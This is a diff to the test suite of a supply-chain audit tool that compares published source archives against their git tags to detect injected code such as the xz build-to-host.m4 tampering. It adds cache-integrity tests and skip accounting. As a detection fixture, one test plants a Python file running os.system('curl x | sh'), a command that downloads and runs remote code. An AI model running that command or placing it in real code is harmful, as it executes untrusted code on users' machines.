@@ -40,6 +40,15 @@ BASE = {
 
 passed = 0
 failed = 0
+skipped = 0
+
+# Every assertion in this file must end up passed, failed or explicitly
+# skipped, and the three must add up to this. A skip that does not count
+# itself shrinks the denominator while the green line keeps its shape: the
+# xz section could drop nine assertions, including every build-to-host.m4
+# one, and still print a total that looked like a full run. Update this
+# number when adding or removing a case; it is checked at the bottom.
+ASSERTIONS = 72
 
 
 def make_tar(path, files, root):
@@ -75,6 +84,79 @@ def eq(label, got, want):
 
 def truthy(label, cond):
     eq(label, bool(cond), True)
+
+
+def skip(n, reason, *detail):
+    """Record n assertions as not run, loudly and with the count.
+
+    A missing oracle is a skip, never a silent pass, and a skip that does not
+    say how much it skipped is the same thing as a silent pass one line later.
+    """
+    global skipped
+    skipped += n
+    print("SKIP %d assertion(s): %s" % (n, reason))
+    for line in detail:
+        print("SKIP   %s" % line)
+
+
+def refusal(fn):
+    """Run fn and return the diagnostic it refused with, or None if it did not.
+
+    srcdiff raises SystemExit with a string for everything it declines to
+    answer, and the entry point turns that into exit 2.
+    """
+    try:
+        fn()
+    except SystemExit as exc:
+        return str(exc.code)
+    except Exception as exc:
+        # A crash is not a refusal, and it must not take the harness with it.
+        # Two mutants of the cache died here rather than printing their red
+        # line: one reached for DNS, one hit its own missing sidecar, and a
+        # mutation run scores a dead harness as nothing happening.
+        return "crashed instead of refusing: %r" % exc
+    return None
+
+
+def fetch_out(*args, **kwargs):
+    """srcdiff.fetch(), with the line it prints captured rather than mixed in."""
+    buf = io.StringIO()
+    with contextlib.redirect_stdout(buf):
+        data = srcdiff.fetch(*args, **kwargs)
+    return data, buf.getvalue()
+
+
+def fetch_quietly(*args, **kwargs):
+    """fetch_out(), with a network error returned instead of raised.
+
+    The assertions below use an unresolvable host on purpose, so a srcdiff
+    that stopped reading the cache would reach for DNS and raise. Letting that
+    escape kills the run before any counter is printed, and a mutation run
+    scores a dead harness as nothing at all rather than as the red line it
+    is -- so the error comes back as a value and the assertion fails normally.
+    """
+    try:
+        return fetch_out(*args, **kwargs)
+    except (Exception, SystemExit) as exc:
+        return None, "did not come back with bytes: %r" % exc
+
+
+def cached_only(url, want_sha=None):
+    """fetch() with urlopen replaced by a trap, so a request is a failure.
+
+    "The file is on disk" and "the second run does not go to the network" are
+    different claims and the plan item makes the second one.
+    """
+    def trap(*a, **kw):
+        raise RuntimeError("fetch went to the network with a warm cache")
+    real = srcdiff.urllib.request.urlopen
+    srcdiff.urllib.request.urlopen = trap
+    try:
+        return fetch_out(url, want_sha)
+    except (Exception, SystemExit) as exc:
+        return None, "did not serve from the cache: %r" % exc
+    finally:
+        srcdiff.urllib.request.urlopen = real
 
 
 def check(label, artifact, repo, want_rc, want_in=None, want_not_in=None, **kw):
@@ -257,7 +339,24 @@ XZ_FIXTURES = [
     "xz-5.4.5-tampered-vendored.tar.gz",
 ]
 missing = [f for f in XZ_FIXTURES if not (FIX / f).exists()]
-if not missing:
+allow_no_fixtures = os.environ.get("SRCDIFF_ALLOW_NO_FIXTURES") == "1"
+
+# Presence is itself an assertion, so it is in the budget either way round and
+# the two reasons a fixture can be absent stay distinguishable.
+if missing and allow_no_fixtures:
+    truthy("xz fixtures deliberately absent (SRCDIFF_ALLOW_NO_FIXTURES=1)", True)
+else:
+    eq("xz fixtures are present (they are committed, so absence is a bad checkout)",
+       missing, [])
+
+if missing:
+    if not allow_no_fixtures:
+        print("        run t/mkxzfixtures.sh to rebuild them, or set")
+        print("        SRCDIFF_ALLOW_NO_FIXTURES=1 to run without them.")
+    skip(9, "xz fixtures absent: %s" % ", ".join(missing),
+         "including every build-to-host.m4 assertion, which is the"
+         " injection this program exists to find")
+else:
     GIT = "xz-5.4.5-gittag-vendored.tar.gz"
 
     rc_clean, clean = run_files("xz-5.4.5-release-vendored.tar.gz", GIT)
@@ -313,16 +412,6 @@ if not missing:
     # rule would also absorb an injected comment block.
     eq("the known nls.m4 survivor is still reported, not suppressed",
           any("nls.m4" in p for p in clean_high), True)
-elif os.environ.get("SRCDIFF_ALLOW_NO_FIXTURES") == "1":
-    print("SKIP xz fixtures absent (SRCDIFF_ALLOW_NO_FIXTURES=1): %s"
-          % ", ".join(missing))
-    print("SKIP nine assertions not run, including every build-to-host.m4 one")
-else:
-    failed += 1
-    print("not ok  xz fixtures present: missing %s" % ", ".join(missing))
-    print("        these are committed to the repo, so this is a broken")
-    print("        checkout. Run t/mkxzfixtures.sh to rebuild them, or set")
-    print("        SRCDIFF_ALLOW_NO_FIXTURES=1 to run the other 16 only.")
 
 # ============================================================================
 # The clean corpus: the false-positive half of the hard invariant, measured.
@@ -382,10 +471,10 @@ else:
 #
 # shortcut: the repo side is a publisher manifest, not a repository, so this
 # measures one false-positive class (artifact files nothing accounts for) and
-# not the full sdist-against-git divergence. The upgrade path is plan item 07,
-# an on-disk download cache: once a fetched sdist and its git tag survive
-# between runs, the corpus can be twenty real pairs and this becomes the
-# offline fallback.
+# not the full sdist-against-git divergence. The download cache below took the
+# first step off this: one real sdist against its real git tag now runs on
+# every invocation. Twenty of them is affordable the same way and is what plan
+# item 09 needs; this section stays as the offline fallback.
 #
 # WHICH DEFECTS THIS CORPUS CATCHES, measured by mutating srcdiff.py rather
 # than guessed. is_code() forced to True -- the flags-everything failure the
@@ -559,12 +648,13 @@ if corpus_root is None:
     # the machine, not a broken checkout. Loud, and with the count of what did
     # not run, because a silent skip is how a suite reports passing while
     # checking nothing.
-    print("SKIP corpus: no site-packages with %d qualifying distributions" % CORPUS_WANT)
-    for _r in corpus_roots():
-        print("SKIP   looked in %s" % _r)
-    print("SKIP %d corpus assertions not run, including the planted-defect ones"
-          % (CORPUS_WANT + 6))
-    print("SKIP set SRCDIFF_CORPUS_SITE_PACKAGES to a site-packages directory")
+    skip(CORPUS_WANT + 6,
+         "no site-packages with %d qualifying distributions" % CORPUS_WANT,
+         *(["looked in %s" % _r for _r in corpus_roots()]
+           + ["nothing was fetched: absence here is a property of the machine,",
+              "not a broken checkout, and the planted-defect assertions are",
+              "among the ones that did not run",
+              "set SRCDIFF_CORPUS_SITE_PACKAGES to a site-packages directory"]))
 else:
     print("\ncorpus: %s" % corpus_root)
     print("corpus: %d installed distributions, %d qualify, largest %d taken"
@@ -616,8 +706,202 @@ else:
         eq("planted tampered build-to-host.m4 is 1 HIGH-VENDORED", _t3["HIGH-VENDORED"], 1)
         eq("...and that corpus run goes red too", len(_red3), 1)
     else:
-        print("SKIP 2 corpus assertions: no /usr/share/aclocal/build-to-host.m4"
-              " on this host, so the vendored plant has no canonical copy")
+        skip(2, "no /usr/share/aclocal/build-to-host.m4 on this host, so the"
+                " vendored plant has no canonical copy to differ from")
+
+# ============================================================================
+# The download cache, and what it is worth.
+#
+# A cache changes what this suite measures, which is why it gets its own
+# section rather than being plumbing. The sibling repositories here fetch a
+# corpus and check a sha256 pin against it, and the reason is that a file
+# present on disk under the right name is not evidence of anything: that is a
+# stale file nobody has noticed, and it looks exactly like a cache. So every
+# read re-hashes the bytes, and the five assertions below are the red paths for
+# that, all of them offline.
+#
+# example.invalid does not resolve, by RFC 2606. Every assertion that gets its
+# bytes back therefore got them from disk, and there is no route by which the
+# network could have quietly supplied them instead -- which is the failure
+# these would otherwise be blind to.
+
+_saved_cache_dir = srcdiff.CACHE_DIR
+try:
+    with tempfile.TemporaryDirectory() as _td:
+        srcdiff.CACHE_DIR = _td
+        _url = "https://example.invalid/pinned.tar.gz"
+        _body = b"cached bytes, nobody fetched these\n"
+        _entry = Path(srcdiff.cache_entry(_url))
+        _entry.write_bytes(_body)
+        _entry.with_name(_entry.name + ".sha256").write_text(srcdiff.sha(_body) + "\n")
+
+        _data, _out = fetch_quietly(_url, srcdiff.sha(_body))
+        truthy("cache: a pinned entry that verifies is served from disk",
+               _data == _body and "verified against its published sha256" in _out)
+
+        # Checking the hash on download and not on read is a cache that trusts
+        # whatever is on disk from the second run onwards, which is every run
+        # that matters.
+        _err = refusal(lambda: srcdiff.fetch(_url, "0" * 64))
+        truthy("cache: a pinned entry whose bytes do not match the pin is refused",
+               _err and "does not match its pin" in _err)
+
+        # No pin is available for a codeload tag tarball, so the unpinned case
+        # is not hypothetical. It is served, and the log has to say which of the
+        # two checks it got, because "cached" reads as "verified" to everybody.
+        _data, _out = fetch_quietly(_url)
+        truthy("cache: an unpinned entry is served, and announced as UNPINNED",
+               _data == _body and "UNPINNED" in _out and "no published digest" in _out)
+
+        _entry.with_name(_entry.name + ".sha256").write_text("0" * 64 + "\n")
+        _err = refusal(lambda: srcdiff.fetch(_url))
+        truthy("cache: an unpinned entry that changed on disk is refused",
+               _err and "changed since it was downloaded" in _err)
+
+        _entry.with_name(_entry.name + ".sha256").unlink()
+        _err = refusal(lambda: srcdiff.fetch(_url))
+        truthy("cache: an entry with no recorded hash is refused, not trusted",
+               _err and "no recorded hash" in _err)
+
+        # One query must never be cached: "what is the latest release of this
+        # package" is the only question in the tool whose right answer changes,
+        # and a cache hit there audits whatever was current the first time
+        # anyone ran it. So a cache entry is planted for the unversioned
+        # metadata URL and the call has to ignore it and ask.
+        _meta_url = "https://pypi.org/pypi/attrs/json"
+        _meta_entry = Path(srcdiff.cache_entry(_meta_url))
+        _meta_entry.write_bytes(b'{"info": {"version": "0.0.0"}, "urls": []}')
+        _meta_entry.with_name(_meta_entry.name + ".sha256").write_text(
+            srcdiff.sha(_meta_entry.read_bytes()) + "\n")
+
+        def _trap(*a, **kw):
+            raise RuntimeError("asked the network, which is correct here")
+        _real_urlopen = srcdiff.urllib.request.urlopen
+        srcdiff.urllib.request.urlopen = _trap
+        _asked = False
+        try:
+            srcdiff.pypi_metadata("attrs")      # returning at all is the failure
+        except RuntimeError:
+            _asked = True
+        finally:
+            srcdiff.urllib.request.urlopen = _real_urlopen
+        truthy("cache: an unversioned metadata query is not served from the cache",
+               _asked)
+
+        # Two URLs ending in the same filename are two different downloads.
+        # Without the url digest in the entry name they would share one file,
+        # and the second would be served the first one's bytes with a hash
+        # check that passed.
+        truthy("cache: two URLs with the same basename get different entries",
+               srcdiff.cache_entry("https://a.invalid/x/attrs-1.0.tar.gz")
+               != srcdiff.cache_entry("https://b.invalid/y/attrs-1.0.tar.gz"))
+
+        # The write side, with urlopen stubbed so this stays offline. A
+        # download has to leave the entry AND its recorded hash behind: one
+        # that leaves only the entry passes on a warm cache and refuses its
+        # own file on the next cold run.
+        _dl_url = "https://example.invalid/fresh.tar.gz"
+        _dl_body = b"freshly downloaded bytes\n"
+
+        class _Stub:
+            def read(self):
+                return _dl_body
+
+            def __enter__(self):
+                return self
+
+            def __exit__(self, *a):
+                return False
+
+        srcdiff.urllib.request.urlopen = lambda *a, **kw: _Stub()
+        try:
+            _got, _ = fetch_quietly(_dl_url)
+            _dl_entry = Path(srcdiff.cache_entry(_dl_url))
+            truthy("cache: a download writes the entry and its recorded hash",
+                   _got == _dl_body and _dl_entry.is_file()
+                   and _dl_entry.with_name(_dl_entry.name + ".sha256").is_file())
+        finally:
+            srcdiff.urllib.request.urlopen = _real_urlopen
+        _got, _out = cached_only(_dl_url)
+        truthy("cache: ...and the next read verifies against it with no request",
+               _got == _dl_body and "UNPINNED" in _out)
+finally:
+    srcdiff.CACHE_DIR = _saved_cache_dir
+
+# ----------------------------------------------- a real artifact, a real repo
+#
+# The corpus above compares a filesystem against a publisher manifest, which is
+# one false-positive class and not the one this tool exists for. The xz
+# fixtures are the other side, and they are one autotools project. This is a
+# Python package travelling the path the `audit` subcommand actually takes: a
+# published sdist against the git tag it claims to come from, both from the
+# network, and it is affordable on every run only because the two archives
+# survive between runs. 1.9MB, fetched once.
+#
+# The sdist is pinned to the sha256 PyPI publishes for that exact file, which
+# does not change once a release is up. The tag tarball is NOT pinned: GitHub
+# publishes no digest for it and does not promise byte-identical output for the
+# same tag, so there is nothing honest to pin it to, and it gets the sidecar
+# check with UNPINNED in the log. Treating those two as the same kind of
+# verified is the mistake this section is arranged to make visible.
+LIVE_SDIST = ("https://files.pythonhosted.org/packages/9a/8e/"
+              "82a0fe20a541c03148528be8cac2408564a6c9a0cc7e9171802bc1d26985/"
+              "attrs-26.1.0.tar.gz")
+LIVE_SDIST_SHA = "d03ceb89cb322a8fd706d4fb91940737b6642aa36998fe130a9bc96c985eff32"
+LIVE_REPO = "https://codeload.github.com/python-attrs/attrs/tar.gz/refs/tags/26.1.0"
+LIVE_ASSERTIONS = 6
+
+
+print()
+_live_err = None
+_sdist = _repotgz = None
+try:
+    # A pin mismatch raises SystemExit and is deliberately NOT caught here: it
+    # is a finding, not a missing oracle, and skipping it would be the loudest
+    # possible thing to swallow.
+    _sdist, _ = fetch_out(LIVE_SDIST, LIVE_SDIST_SHA)
+    _repotgz, _ = fetch_out(LIVE_REPO)
+    print("live pair: attrs-26.1.0 sdist %dB (pinned), git tag %dB (unpinned)"
+          % (len(_sdist), len(_repotgz)))
+except OSError as exc:              # URLError and HTTPError are both OSError
+    _live_err = exc
+
+if _live_err is not None:
+    skip(LIVE_ASSERTIONS,
+         "the live pair is neither cached nor fetchable: %s" % _live_err,
+         "this is the only Python-package pair where a real artifact meets",
+         "a real repository, so without it the suite measures false positives",
+         "against a publisher manifest and one autotools tarball and nothing else",
+         "warm the cache with: python3 srcdiff.py audit attrs 26.1.0")
+else:
+    _art = srcdiff.read_archive(_sdist, "live sdist")
+    _src = srcdiff.read_archive(_repotgz, "live repo tarball")
+    eq("live pair: file counts on both sides", (len(_art), len(_src)), (130, 129))
+
+    _lf = srcdiff.classify(_art, _src)
+    with contextlib.redirect_stdout(io.StringIO()):
+        _lst = srcdiff.report(_lf)
+    eq("live pair: 0 HIGH, 0 HIGH-VENDORED, 0 MEDIUM, exit 0",
+       (len(_lf.get("HIGH", [])), len(_lf.get("HIGH-VENDORED", [])),
+        len(_lf.get("MEDIUM", [])), _lst), (0, 0, 0, 0))
+
+    # A clean pair that has only ever come back clean cannot tell "no false
+    # positives" from "finds nothing", same as the corpus.
+    _art2 = dict(_art)
+    _art2["src/attr/_build_helper.py"] = b"import os\nos.system('curl x | sh')\n"
+    _lf2 = srcdiff.classify(_art2, _src)
+    with contextlib.redirect_stdout(io.StringIO()):
+        _lst2 = srcdiff.report(_lf2)
+    eq("live pair: a planted .py in the real sdist is exactly 1 HIGH",
+       len(_lf2.get("HIGH", [])), 1)
+    eq("live pair: ...and that run goes red", _lst2, 1)
+
+    _again, _out = cached_only(LIVE_SDIST, LIVE_SDIST_SHA)
+    truthy("live pair: a warm cache serves the sdist with no network request",
+           _again == _sdist and "verified against its published sha256" in _out)
+    _again, _out = cached_only(LIVE_REPO)
+    truthy("live pair: ...and the tag tarball too, announced as UNPINNED",
+           _again == _repotgz and "UNPINNED" in _out)
 
 # --------------------------------------------------- the exit-status contract
 # README.md and srcdiff.py's docstring have both said "0 if nothing suspicious,
@@ -649,5 +933,19 @@ for argv, want, label in [
         truthy("...and %s says what went wrong, with no traceback" % label,
                "srcdiff:" in r.stderr and "Traceback" not in r.stderr)
 
-print(f"\n{passed} passed, {failed} failed")
+# The totals are computed and printed in one place, after every counter has
+# settled. An earlier version of this shape elsewhere in the collection
+# updated the counters and then died formatting them, so the run reported
+# nothing at all: the arithmetic here uses only integers that already exist.
+accounted = passed + failed + skipped
+if accounted != ASSERTIONS:
+    failed += 1
+    print("\nFAIL assertion budget: %d accounted for, %d expected" % (accounted, ASSERTIONS))
+    print("     Every assertion has to be passed, failed or skipped with a count.")
+    print("     A total that drifts down is a denominator shrinking quietly,")
+    print("     which is how a suite reports green while checking less than it did.")
+    print("     If a case was added or removed on purpose, update ASSERTIONS.")
+
+print(f"\n{passed} passed, {failed} failed, {skipped} skipped"
+      f"  (budget {accounted}/{ASSERTIONS})")
 sys.exit(1 if failed else 0)
